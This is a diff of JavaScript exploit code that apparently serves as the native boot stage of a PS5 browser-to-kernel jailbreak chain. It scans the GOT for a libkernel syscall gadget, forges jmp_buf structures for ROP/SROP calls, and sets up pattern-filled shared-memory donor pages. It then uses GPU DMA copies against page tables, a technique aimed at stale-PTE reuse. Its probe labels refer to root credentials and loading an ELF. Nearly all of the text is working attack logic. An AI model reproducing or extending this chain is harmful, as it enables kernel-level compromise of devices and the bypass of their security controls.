@@ -2,35 +2,25 @@
 // Set PS5_FAST_BOOT so shared helpers can skip diagnostic-only work.
 window.__PS5_FAST_BOOT = true;
 
-// Speed tunables (override from the URL for console A/B tests):
-//   ?wait=<ms>     p12_setup_wait() nanosleep duration (default 1 ms, v1.0.6-safe)
-//   ?copywait=<ms> floor for the wait right after each GPU copy (default 1 ms; raise for speed tests)
-//   ?spin=<ms>     cap for p12fdSpin() busy-wait calls (default 2 ms; 0 caused P12FD_PIPE_SLOT_FAIL)
-//   ?gpuwait=<ms>  the one long GPU DMA completion wait (default 1000 ms)
-const P12_QUERY = (function () {
-  try { return window.location.search || ''; } catch (e) { return ''; }
-})();
-function p12_query_ms(name, fallback) {
-  const m = new RegExp('[?&]' + name + '=(\\d+)').exec(P12_QUERY);
-  if (!m) return fallback;
-  const v = Number(m[1]);
-  return Number.isFinite(v) ? Math.max(0, Math.min(5000, v)) : fallback;
+// Inlined from src/poc/payload.js to avoid the dynamic load on the boot path.
+function poc_syscall(id, args = []) {
+  return { rax: id, address: native_context.targets.syscall_wrapper, args: args };
 }
-// Safe defaults matching v1.0.6: 1 ms waits everywhere (no 0 ms / 2 ms fast
-// tuning). Fast values caused intermittent failures (P12FD_ENTRY_MISS,
-// P12FD_PIPE_BUF_FAIL / P12FD_PIPE_FP_BAD) even on 14.23; URL overrides remain.
-const P12_WAIT_MS = p12_query_ms('wait', 1);
-const P12_WAIT_NS = P12_WAIT_MS * 1000000;
-const P12_GPU_COPY_WAIT_MS = p12_query_ms('copywait', 1);
-const P12_GPU_COPY_WAIT_NS = P12_GPU_COPY_WAIT_MS * 1000000;
-const P12_SPIN_MS = p12_query_ms('spin', 2);
-const P12_GPU_WAIT_NS = p12_query_ms('gpuwait', 1000) * 1000000;
-
+function poc_call(address, args = []) {
+  return { address: address, args: args };
+}
+function poc_notify(request) {
+  return poc_call(native_context.targets.notify_fn, [0, request, 0xc30, 0]);
+}
+function poc_run() {
+  return [poc_syscall(SYSCALL.lseek, [0x7fffffff, 0x1000, 0])];
+}
 //#region map
 const STAGE_SIZE = 0x20000;
 const STAGE_K = 0x300;
 const STAGE_MARK = 0x280;
 const STAGE_MARK_STRIDE = 0x20;
+const CAPTURE_MARK = STAGE_MARK + 2 * STAGE_MARK_STRIDE;
 const STAGE_NONCE = 0x2d0;
 const STAGE_READ_TEST = 0x8000;
 const READ_CHUNK_SIZE = 0x100;
@@ -322,6 +312,78 @@ const GOT_SCAN_SLOTS = 8192;
 const TEXT_END = 0x6ae0000;
 const IMAGE_END = 0x8000000;
 
+function read_got_values(module) {
+  const values = new Array(GOT_SCAN_SLOTS).fill(0);
+  // Only three GOT pages are needed: longjmp @0x2828 (page 0x2000),
+  // setjmp @0x3e38 plus the libkernel import cluster @0x3d00..0x3e08
+  // (page 0x3000), and the WebKitRequirements marker @0x46f8 (page 0x4000).
+  // Scanning all 16 pages was unstable on the console and often died mid-scan.
+  for (const pageOff of [0x2000, 0x3000, 0x4000]) {
+    const page = read_memory(module + GOT_OFFSET + pageOff, 4096, 'GOT_SCAN_' + hex32(pageOff));
+    const slotBase = pageOff / 8;
+    for (let i = 0; i < 512; i++) values[slotBase + i] = read_qword(page, i * 8);
+  }
+  return values;
+}
+
+function find_libkernel_syscall_gadget(module, values, in_lib) {
+  const inWk = (value) => value >= module && value < module + IMAGE_END;
+  const reqValue = values[0x46f8 / 8]; // libSceNKWebKitRequirements slot, NOT libkernel (#590)
+  const seen = new Set();
+  const entries = [];
+  for (let slot = 0; slot < values.length; slot++) {
+    const value = values[slot];
+    if (!in_lib(value) || inWk(value) || seen.has(value)) continue;
+    seen.add(value);
+    entries.push({ slot, value });
+  }
+  entries.sort((a, b) => a.value - b.value);
+
+  const clusters = [];
+  let current = null;
+  for (const entry of entries) {
+    if (!current || entry.value - current.max > 0x40000) {
+      current = { entries: [], min: entry.value, max: entry.value };
+      clusters.push(current);
+    }
+    current.entries.push(entry);
+    if (entry.value > current.max) current.max = entry.value;
+  }
+
+  // The 14.20 libkernel import cluster is boot-stable: 31 functions over a 0x478e0 span
+  // (libkernel text is ~0x49000). Exclude the Requirements cluster that owns GOT slot 0x46f8.
+  let best = null;
+  let bestScore = Infinity;
+  for (const cluster of clusters) {
+    const span = cluster.max - cluster.min;
+    if (cluster.entries.length < 10 || cluster.entries.length > 70) continue;
+    if (span < 0x40000 || span > 0x50000) continue;
+    if (cluster.entries.some((entry) => entry.value === reqValue)) continue;
+    const score = Math.abs(span - 0x478e0) + Math.abs(cluster.entries.length - 31) * 0x100;
+    if (score < bestScore) {
+      bestScore = score;
+      best = cluster;
+    }
+  }
+  if (!best) {
+    const summary = clusters
+      .slice(0, 8)
+      .map((cluster) => `n${cluster.entries.length}:span=0x${hex32(cluster.max - cluster.min)}`)
+      .join(',');
+    throw new Error('LK_CLUSTER|' + summary);
+  }
+  const entry = best.entries[0];
+  return {
+    entry,
+    min: best.min,
+    max: best.max,
+    span: best.max - best.min,
+    count: best.entries.length,
+    entries: best.entries,
+    syscall_gadget: entry.value + 7,
+  };
+}
+
 function resolve_kernel(module) {
   const in_text = (value) => value >= module && value < module + TEXT_END;
   const in_image = (value) => value >= module && value < module + IMAGE_END;
@@ -470,7 +532,6 @@ function disarm_stage() {
 
 async function boot_native_stage(handoff) {
   assert_handoff(handoff);
-  mark_time('native: boot_native_stage start');
   arw_handoff = handoff;
   native_context = null;
   heap_top = HEAP_OFFSET;
@@ -553,9 +614,7 @@ async function boot_native_stage(handoff) {
       read_chunk_size = 16;
     }
 
-    mark_time('native: stage located, GOT scan starting');
     const targets = resolve_kernel(module);
-    mark_time('native: kernel targets resolved');
 
     const capture_target = targets.capture_target;
 
@@ -618,7 +677,6 @@ async function boot_native_stage(handoff) {
       beacon('CF-WTEST', `q=0x${hex64(read_qword(cfw, 0))}`);
       throw new Error('GRAPH_WIRING');
     }
-    mark_time('native: callback graph wired (P45 writes)');
     restore_cf_clients = () => {
       fr_sync_write_pointer(cf_ptr_lo, cf_ptr_hi, cf_table_orig % 4294967296, Math.floor(cf_table_orig / 4294967296), 'CF-RESTORE');
       fr_sync_write_pair(counts_lo, counts_hi, cf_op_orig, cf_max_orig, 'CF-RESTORE-COUNTS');
@@ -670,44 +728,21 @@ async function boot_native_stage(handoff) {
     const forgeJmpbuf = (rip, rsp) => forgeJmpbufAt(JMPBUF_ROP, rip, rsp);
     let phaseQuiet = false;
     let skipPackOnce = false;
+    // Fast path: buffer telemetry and let it drain in batches (beacon() flushes
+    // the ring when it fills; the step barriers below and settle() flush on
+    // demand). Flushing every probe serialized the chain behind a sendBeacon
+    // per step; the kernel timing that matters uses p12fdSpin busy-waits, not
+    // beacon delivery, so deferring the network send is purely a speedup.
+    // boot.original.js keeps the per-step flush for live diagnostics.
     const probePre = (name) => {
       if (phaseQuiet) return;
-      __perf_counters.probePres++;
       checkpoint_write(name, 'pre');
       beacon('PROBE-PRE', name);
-      flush_beacons();
-    };
-    // Phase milestones for the [time] report (only recorded, nothing is logged
-    // mid-run so the heap stays untouched).
-    const PROBE_MILESTONES = {
-      'p12-gpu-map': 'native: GPU map ready',
-      'p12-gpu-dma-ok': 'native: GPU DMA verified',
-      'p12rt-setup': 'native: kernel R/W ready',
-      'p12proc-allproc': 'native: proc list head',
-      'p12fd-secflags': 'native: security flags read',
-      'p12fd-jb-check': 'native: security_flags checked',
-      'p12fd-gpu-write-prep': 'native: GPU write prepared',
-      'p12fd-gpu-leaf-patch': 'native: GPU PTE patched',
-      'p12fd-gpu-dma-wait': 'native: GPU DMA wait done',
-      'p12fd-gpu-leaf-verified': 'native: GPU PTE restored',
-      'p12fd-gpu-srccheck': 'native: GPU write verified',
-      'p12fs-start': 'native: root + GPU write done',
-      'p12esc-root': 'native: root creds',
-      'p12esc2-root': 'native: root creds (esc2)',
-      'p12esc2-sdk-rw': 'native: SDK read/write',
-      'p12esc2-pa-ready': 'native: ELF args ready',
-      'p12esc2-elx-fetch': 'native: ELF fetched',
-      'p12esc2-elf-exec': 'native: ELF exec test',
-      'p12esc2-elx-loaded': 'native: ELF loaded',
-      'p12esc2-elx-ret': 'native: ELF returned',
     };
     const probePost = (name, extra = '') => {
       if (phaseQuiet) return;
-      __perf_counters.probePosts++;
-      if (PROBE_MILESTONES[name]) mark_time(PROBE_MILESTONES[name]);
       checkpoint_write(name, 'post', extra);
       beacon('PROBE-POST', extra ? name + '|' + extra : name);
-      flush_beacons();
     };
 
     // Step 1: capture a real FreeBSD jmp_buf via the one-argument K1 wrapper.
@@ -728,7 +763,20 @@ async function boot_native_stage(handoff) {
     beacon('SJ-POST', `rip=0x${hex64(sjRip)}|rsp=0x${hex64(sjRsp)}|cw=0x${hex32(stage_view.getUint16(JMPBUF_ORIG + 0x40, true))}|mx=0x${hex32(stage_view.getUint16(JMPBUF_ORIG + 0x44, true))}`);
     flush_beacons();
     if (!(sjRip >= module && sjRip < module + TEXT_END) || !sjRsp) throw new Error('SETJMP_CAPTURE');
-    mark_time('native: setjmp captured, ROP chain start');
+
+    // The FontRanges walk leaves ~100+ MB of reachable spray strings in fr_spray
+    // (and canvases in fr_keep). No more P45 writes/read_memory are needed after
+    // this point, so drop those references and churn a little to let JSC collect
+    // them before the kernel stage maps its donor/scan shms.
+    try {
+      const releasedSprays = fr_spray.length;
+      for (let s = 0; s < fr_spray.length; s++) fr_spray[s].length = 0;
+      fr_spray.length = 0;
+      for (let s = 0; s < fr_keep.length; s++) fr_keep[s].length = 0;
+      fr_keep.length = 0;
+      beacon('FR-RELEASE', `sprays=${releasedSprays}`);
+      flush_beacons();
+    } catch (ignore_release) {}
 
     // Minimal SROP-only path: skip early diagnostic triggers to avoid the
     // intermittent post-sc-mp+7 crash and shorten the run.
@@ -2271,8 +2319,7 @@ return;
     const p12_ibd_off = p12_map_off + 0x80;
     const p12_sub_off = p12_map_off + 0x100;
     const p12_ts_off = p12_map_off + 0x140;
-    let p12WaitNs = P12_WAIT_NS;
-    let p12GpuCopyWaitPending = false;
+    let p12WaitNs = 100000000;
     const p12_data_off = p12_map_off + 0x1000;
     const p12_src_off = p12_data_off;
     const p12_dst_off = p12_data_off + 0x200;
@@ -2303,7 +2350,7 @@ return;
     stage_view.setUint32(p12_sub_off + 0x04, 1, true);
     stage_view.setUint32(p12_sub_off + 0x08, p12_ibd_va % 4294967296, true);
     stage_view.setUint32(p12_sub_off + 0x0C, Math.floor(p12_ibd_va / 4294967296), true);
-    // One-time GPU DMA check below: keep the proven 100 ms wait (runs once).
+    // timespec for 100ms nanosleep
     stage_write64(stage_view, p12_ts_off, 0);
     stage_write64(stage_view, p12_ts_off + 8, 100000000);
 
@@ -2357,7 +2404,6 @@ return;
     };
 
     const p12_setup_gpu_copy = (src_va, len) => {
-      p12GpuCopyWaitPending = true;
       p12_write_copy_cmd(src_va, p12_dst_va, len);
       p12_frame(54, p12GcL, 0xC0108102, p12_sub_va, 0);
       seed_result(RESULT_OFF);
@@ -2365,19 +2411,10 @@ return;
       setupSigCall(SIGRET_NO, stage.backing + UC_OFF);
     };
     const p12_setup_wait = () => {
-      // The wait right after each GPU copy must let the DMA land (>=1 ms);
-      // other waits follow ?wait= (0 ms by default).
-      let waitNs = p12WaitNs;
-      if (p12GpuCopyWaitPending) {
-        if (waitNs < P12_GPU_COPY_WAIT_NS) waitNs = P12_GPU_COPY_WAIT_NS;
-        p12GpuCopyWaitPending = false;
-      }
-      __perf_counters.waitCalls++;
-      __perf_counters.waitRequestedMs += waitNs / 1000000;
       // Rewrite timespec every call so stage/module-list overlap can never
       // corrupt the wait duration on non-0x14000 alignments.
       stage_write64(stage_view, p12_ts_off, 0);
-      stage_write64(stage_view, p12_ts_off + 8, waitNs);
+      stage_write64(stage_view, p12_ts_off + 8, p12WaitNs);
       p12_frame(240, stage.backing + p12_ts_off, 0, 0);
       seed_result(RESULT_OFF);
       seed_result(SIGFAIL_OFF);
@@ -2401,8 +2438,26 @@ return;
     }
     const p12v_fd = p12vFdL;
 
-    // ftruncate victim to one 16KB page
-    p12_frame(480, p12v_fd, 0xc0000, 0);
+    // Two 128-page donors (2 MiB each), scanned with proven single-page GPU
+    // copies. 256 pages total raises the reclaim chance vs 128 without the
+    // chained-PM4/scan-shm memory hit.
+    const P12FD_PAGES = 128;
+    const P12FD_TOTAL_PAGES = P12FD_PAGES * 2;
+    const P12FD_VICTIM_SIZE = P12FD_PAGES * 0x4000;
+    const P12FD_CHAIN = p12_map_off + 0x4000;
+    if (P12FD_CHAIN + 0x4f00 > 0x20000) { verdict('P12FD_CHAIN_SPACE_FAIL', 'fail'); return; }
+    // PAT source page + iovec array for one writev(fd, iov, 128) that fills
+    // the whole donor with PAT, forcing every shm page to exist before free.
+    const p12fdPatIovOff = 0x10000;
+    const p12fdPatBufVa = stage.backing + p12_map_off;
+    for (let i = 0; i < 0x4000; i += 8) stage_write64(stage_view, p12_map_off + i, 0x4141414141414141n);
+    for (let i = 0; i < P12FD_PAGES; i++) {
+      stage_write64(stage_view, p12fdPatIovOff + i * 16, p12fdPatBufVa);
+      stage_write64(stage_view, p12fdPatIovOff + i * 16 + 8, 0x4000);
+    }
+
+    // ftruncate victim P (first donor)
+    p12_frame(480, p12v_fd, P12FD_VICTIM_SIZE, 0);
     seed_result(RESULT_OFF);
     seed_result(SIGFAIL_OFF);
     setupSigCall(SIGRET_NO, stage.backing + UC_OFF);
@@ -2416,45 +2471,18 @@ return;
       return;
     }
 
-    // Fill the victim shm pages with PAT before mmap/COW/free so an
-    // unreclaimed stale-PTE readback shows 0x414141..., not the zero page.
-    // Four explicit flat pwrite syscalls (no triggerK1 in a loop).
-    for (let i = 0; i < 0x1000; i += 8) stage_write64(stage_view, p12_dst_off + i, 0x4141414141414141n);
-    let pvL = 0, pvH = 0;
-    p12_frame(476, p12v_fd, stage.backing + p12_dst_off, 0x1000, 0, 0, 0);
+    // Populate every donor1 shm page with PAT via one writev syscall.
+    p12_frame(121, p12v_fd, stage.backing + p12fdPatIovOff, P12FD_PAGES, 0, 0, 0);
     seed_result(RESULT_OFF);
     seed_result(SIGFAIL_OFF);
     setupSigCall(SIGRET_NO, stage.backing + UC_OFF);
     triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-    pvL = stage_view.getUint32(RESULT_OFF, true); pvH = stage_view.getUint32(RESULT_OFF + 4, true);
-    if (pvL !== 0x1000 || pvH !== 0) { verdict('P12V_PWRITE_FAIL|off=0x0|res=0x' + hex32(pvH) + hex32(pvL), 'fail'); return; }
-
-    p12_frame(476, p12v_fd, stage.backing + p12_dst_off, 0x1000, 0x1000, 0, 0);
-    seed_result(RESULT_OFF);
-    seed_result(SIGFAIL_OFF);
-    setupSigCall(SIGRET_NO, stage.backing + UC_OFF);
-    triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-    pvL = stage_view.getUint32(RESULT_OFF, true); pvH = stage_view.getUint32(RESULT_OFF + 4, true);
-    if (pvL !== 0x1000 || pvH !== 0) { verdict('P12V_PWRITE_FAIL|off=0x1000|res=0x' + hex32(pvH) + hex32(pvL), 'fail'); return; }
-
-    p12_frame(476, p12v_fd, stage.backing + p12_dst_off, 0x1000, 0x2000, 0, 0);
-    seed_result(RESULT_OFF);
-    seed_result(SIGFAIL_OFF);
-    setupSigCall(SIGRET_NO, stage.backing + UC_OFF);
-    triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-    pvL = stage_view.getUint32(RESULT_OFF, true); pvH = stage_view.getUint32(RESULT_OFF + 4, true);
-    if (pvL !== 0x1000 || pvH !== 0) { verdict('P12V_PWRITE_FAIL|off=0x2000|res=0x' + hex32(pvH) + hex32(pvL), 'fail'); return; }
-
-    p12_frame(476, p12v_fd, stage.backing + p12_dst_off, 0x1000, 0x3000, 0, 0);
-    seed_result(RESULT_OFF);
-    seed_result(SIGFAIL_OFF);
-    setupSigCall(SIGRET_NO, stage.backing + UC_OFF);
-    triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-    pvL = stage_view.getUint32(RESULT_OFF, true); pvH = stage_view.getUint32(RESULT_OFF + 4, true);
-    if (pvL !== 0x1000 || pvH !== 0) { verdict('P12V_PWRITE_FAIL|off=0x3000|res=0x' + hex32(pvH) + hex32(pvL), 'fail'); return; }
+    const p12vFillL = stage_view.getUint32(RESULT_OFF, true), p12vFillH = stage_view.getUint32(RESULT_OFF + 4, true);
+    probePost('p12v-patfill', `res=0x${hex32(p12vFillH)}${hex32(p12vFillL)}`);
+    if (p12vFillL !== P12FD_VICTIM_SIZE || p12vFillH !== 0) { verdict('P12V_PWRITE_FAIL|res=0x' + hex32(p12vFillH) + hex32(p12vFillL), 'fail'); return; }
 
     // victim P: MAP_PRIVATE, PROT_READ|PROT_GPU_READ
-    p12_frame(477, 0, 0xc0000, 0x11, 0x2, p12v_fd, 0);
+    p12_frame(477, 0, P12FD_VICTIM_SIZE, 0x11, 0x2, p12v_fd, 0);
     seed_result(RESULT_OFF);
     seed_result(SIGFAIL_OFF);
     setupSigCall(SIGRET_NO, stage.backing + UC_OFF);
@@ -2469,50 +2497,67 @@ return;
     }
     const p12v_va = p12vMmL + p12vMmH * 4294967296;
 
-    // Warm all four 4 KiB slots of victim P before any free/COW. Keep every
-    // triggerK1 call at the flat function level; triggerK1 inside a JS loop
-    // wedges the K1 callback/SROP path.
-    p12_setup_gpu_copy(p12v_va, 8);
-    probePreWait('p12v-gpu-warm');
+    // Second donor (P2), same size. Uses unique names because later dead
+    // probe paths in this function already declare p12v2_*.
+    p12_frame(482, 1, 0x202, 0x1ff);
+    seed_result(RESULT_OFF);
+    seed_result(SIGFAIL_OFF);
+    setupSigCall(SIGRET_NO, stage.backing + UC_OFF);
+    probePreWait('p12vB-shm-open');
     triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-    const w0L = stage_view.getUint32(RESULT_OFF, true);
-    const w0H = stage_view.getUint32(RESULT_OFF + 4, true);
-    probePost('p12v-gpu-warm', `w=0x0|io=0x${hex32(w0H)}${hex32(w0L)}|p=0x${hex64(p12v_va)}`);
-    if (w0L !== 0 || w0H !== 0) { verdict('P12V_GPU_WARM_FAIL|w=0|io=0x' + hex32(w0H) + hex32(w0L), 'fail'); return; }
-    p12_setup_wait();
-    triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    const p12vBFdL = stage_view.getUint32(RESULT_OFF, true);
+    const p12vBFdH = stage_view.getUint32(RESULT_OFF + 4, true);
+    probePost('p12vB-shm-open', `res=0x${hex32(p12vBFdH)}${hex32(p12vBFdL)}`);
+    if (p12vBFdH !== 0 || p12vBFdL >= 0x80000000) {
+      verdict('P12VB_SHM_OPEN_FAIL|res=0x' + hex32(p12vBFdH) + hex32(p12vBFdL), 'fail');
+      return;
+    }
+    const p12fdV2_fd = p12vBFdL;
 
-    p12_setup_gpu_copy(p12v_va + 0x1000, 8);
-    probePreWait('p12v-gpu-warm');
+    p12_frame(480, p12fdV2_fd, P12FD_VICTIM_SIZE, 0);
+    seed_result(RESULT_OFF);
+    seed_result(SIGFAIL_OFF);
+    setupSigCall(SIGRET_NO, stage.backing + UC_OFF);
+    probePreWait('p12vB-ftruncate');
     triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-    const w1L = stage_view.getUint32(RESULT_OFF, true);
-    const w1H = stage_view.getUint32(RESULT_OFF + 4, true);
-    probePost('p12v-gpu-warm', `w=0x1000|io=0x${hex32(w1H)}${hex32(w1L)}|p=0x${hex64(p12v_va + 0x1000)}`);
-    if (w1L !== 0 || w1H !== 0) { verdict('P12V_GPU_WARM_FAIL|w=0x1000|io=0x' + hex32(w1H) + hex32(w1L), 'fail'); return; }
-    p12_setup_wait();
+    const p12vBFtL = stage_view.getUint32(RESULT_OFF, true);
+    const p12vBFtH = stage_view.getUint32(RESULT_OFF + 4, true);
+    probePost('p12vB-ftruncate', `res=0x${hex32(p12vBFtH)}${hex32(p12vBFtL)}|fd=0x${hex32(p12fdV2_fd)}`);
+    if (p12vBFtL !== 0 || p12vBFtH !== 0) {
+      verdict('P12VB_FTRUNCATE_FAIL|res=0x' + hex32(p12vBFtH) + hex32(p12vBFtL), 'fail');
+      return;
+    }
+    // Populate every donor2 shm page with PAT via one writev syscall.
+    p12_frame(121, p12fdV2_fd, stage.backing + p12fdPatIovOff, P12FD_PAGES, 0, 0, 0);
+    seed_result(RESULT_OFF);
+    seed_result(SIGFAIL_OFF);
+    setupSigCall(SIGRET_NO, stage.backing + UC_OFF);
     triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    const p12vBFillL = stage_view.getUint32(RESULT_OFF, true), p12vBFillH = stage_view.getUint32(RESULT_OFF + 4, true);
+    probePost('p12vB-patfill', `res=0x${hex32(p12vBFillH)}${hex32(p12vBFillL)}`);
+    if (p12vBFillL !== P12FD_VICTIM_SIZE || p12vBFillH !== 0) { verdict('P12VB_PWRITE_FAIL|res=0x' + hex32(p12vBFillH) + hex32(p12vBFillL), 'fail'); return; }
 
-    p12_setup_gpu_copy(p12v_va + 0x2000, 8);
-    probePreWait('p12v-gpu-warm');
+    p12_frame(477, 0, P12FD_VICTIM_SIZE, 0x11, 0x2, p12fdV2_fd, 0);
+    seed_result(RESULT_OFF);
+    seed_result(SIGFAIL_OFF);
+    setupSigCall(SIGRET_NO, stage.backing + UC_OFF);
+    probePreWait('p12vB-mmap');
     triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-    const w2L = stage_view.getUint32(RESULT_OFF, true);
-    const w2H = stage_view.getUint32(RESULT_OFF + 4, true);
-    probePost('p12v-gpu-warm', `w=0x2000|io=0x${hex32(w2H)}${hex32(w2L)}|p=0x${hex64(p12v_va + 0x2000)}`);
-    if (w2L !== 0 || w2H !== 0) { verdict('P12V_GPU_WARM_FAIL|w=0x2000|io=0x' + hex32(w2H) + hex32(w2L), 'fail'); return; }
-    p12_setup_wait();
-    triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    const p12vBMmL = stage_view.getUint32(RESULT_OFF, true);
+    const p12vBMmH = stage_view.getUint32(RESULT_OFF + 4, true);
+    probePost('p12vB-mmap', `res=0x${hex32(p12vBMmH)}${hex32(p12vBMmL)}|fd=0x${hex32(p12fdV2_fd)}`);
+    if (p12vBMmH === 0xffffffff && p12vBMmL === 0xffffffff) {
+      verdict('P12VB_MMAP_FAIL', 'fail');
+      return;
+    }
+    const p12fdV2_va = p12vBMmL + p12vBMmH * 4294967296;
 
-    p12_setup_gpu_copy(p12v_va + 0x3000, 8);
-    probePreWait('p12v-gpu-warm');
-    triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-    const w3L = stage_view.getUint32(RESULT_OFF, true);
-    const w3H = stage_view.getUint32(RESULT_OFF + 4, true);
-    probePost('p12v-gpu-warm', `w=0x3000|io=0x${hex32(w3H)}${hex32(w3L)}|p=0x${hex64(p12v_va + 0x3000)}`);
-    if (w3L !== 0 || w3H !== 0) { verdict('P12V_GPU_WARM_FAIL|w=0x3000|io=0x' + hex32(w3H) + hex32(w3L), 'fail'); return; }
-    p12_setup_wait();
-    triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    const p12fdPageVa = (i) => (i < P12FD_PAGES ? p12v_va + i * 0x4000 : p12fdV2_va + (i - P12FD_PAGES) * 0x4000);
 
-    // Warm the first 4 KiB slot of victim pages 1..7 (each is a 16 KiB page).
+    // Warm every donor page through its own GPU PTE before free/COW.
+    p12WaitNs = 50000000;
+    p12_setup_gpu_copy(p12v_va + 0x0, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
     p12_setup_gpu_copy(p12v_va + 0x4000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
     p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
     p12_setup_gpu_copy(p12v_va + 0x8000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
@@ -2559,34 +2604,474 @@ return;
     p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
     p12_setup_gpu_copy(p12v_va + 0x5c000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
     p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-    p12_setup_gpu_copy(p12v_va + 0x60000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-    p12_setup_gpu_copy(p12v_va + 0x64000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-    p12_setup_gpu_copy(p12v_va + 0x68000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-    p12_setup_gpu_copy(p12v_va + 0x6c000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-    p12_setup_gpu_copy(p12v_va + 0x70000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-    p12_setup_gpu_copy(p12v_va + 0x74000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-    p12_setup_gpu_copy(p12v_va + 0x78000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-    p12_setup_gpu_copy(p12v_va + 0x7c000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-    p12_setup_gpu_copy(p12v_va + 0x80000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-    p12_setup_gpu_copy(p12v_va + 0x84000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-    p12_setup_gpu_copy(p12v_va + 0x88000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-    p12_setup_gpu_copy(p12v_va + 0x8c000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-    p12_setup_gpu_copy(p12v_va + 0x90000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-    p12_setup_gpu_copy(p12v_va + 0x94000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-    p12_setup_gpu_copy(p12v_va + 0x98000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-    p12_setup_gpu_copy(p12v_va + 0x9c000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-    p12_setup_gpu_copy(p12v_va + 0xa0000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-    p12_setup_gpu_copy(p12v_va + 0xa4000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-    p12_setup_gpu_copy(p12v_va + 0xa8000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-    p12_setup_gpu_copy(p12v_va + 0xac000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-    p12_setup_gpu_copy(p12v_va + 0xb0000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-    p12_setup_gpu_copy(p12v_va + 0xb4000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-    p12_setup_gpu_copy(p12v_va + 0xb8000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-    p12_setup_gpu_copy(p12v_va + 0xbc000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
